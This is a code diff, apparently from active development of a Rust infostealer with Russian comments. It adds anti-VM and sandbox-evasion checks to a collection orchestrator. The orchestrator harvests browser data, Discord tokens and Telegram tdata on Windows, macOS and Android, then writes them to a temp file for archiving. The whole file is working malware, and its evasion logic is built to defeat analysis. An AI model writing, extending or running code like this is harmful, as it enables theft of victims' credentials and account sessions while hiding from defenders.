@@ -1,12 +1,10 @@
-// rust | src/extractor.rs | runtime: Win/macOS/Android | цель: оркестратор сбора
+// rust | src/extractor.rs | runtime: Win/macOS/Android | цель: оркестратор сбора + anti-vm
 use std::thread;
 use std::time::Duration;
 use serde_json::{json, Value};
 
-mod browser;
-mod system;
-
 pub fn is_sandboxed() -> bool {
+    // 1. Базовые проверки (отладчик, env, docker)
     #[cfg(windows)]
     {
         use windows_sys::Win32::System::Diagnostics::Debug::IsDebuggerPresent;
@@ -48,6 +46,15 @@ pub fn is_sandboxed() -> bool {
             return true;
         }
     }
+
+    // 2. Продвинутые проверки VM (RAM, CPU, RDTSC, MAC, Disk, Registry)
+    #[cfg(windows)]
+    {
+        if crate::anti_vm::is_vm() {
+            return true;
+        }
+    }
+
     false
 }
 
@@ -84,7 +91,6 @@ fn browser_roots() -> Vec<(&'static str, std::path::PathBuf)> {
     ]
 }
 
-/// Discord токены (Windows/macOS).
 fn harvest_discord() -> Vec<Value> {
     let mut out = Vec::new();
     #[cfg(windows)]
@@ -132,7 +138,6 @@ fn harvest_discord() -> Vec<Value> {
     out
 }
 
-/// Telegram tdata (Windows).
 #[cfg(windows)]
 fn harvest_telegram() -> Vec<Value> {
     let mut out = Vec::new();
@@ -169,20 +174,19 @@ pub fn gather_all() -> Value {
     let mut browsers = Vec::new();
     for (tag, root) in browser_roots() {
         if root.exists() {
-            if let Some(b) = browser::harvest_browser(&root, tag) {
+            if let Some(b) = crate::browser::harvest_browser(&root, tag) {
                 browsers.push(b);
             }
         }
     }
 
     let result = json!({
-        "system": system::gather_system(),
+        "system": crate::system::gather_system(),
         "browsers": browsers,
         "discord": harvest_discord(),
         "telegram": harvest_telegram()
     });
 
-    // Сохраняем в temp для archiver
     let out_path = std::env::temp_dir().join("justice_data.json");
     let _ = std::fs::write(&out_path, serde_json::to_string_pretty(&result).unwrap_or_default());
 
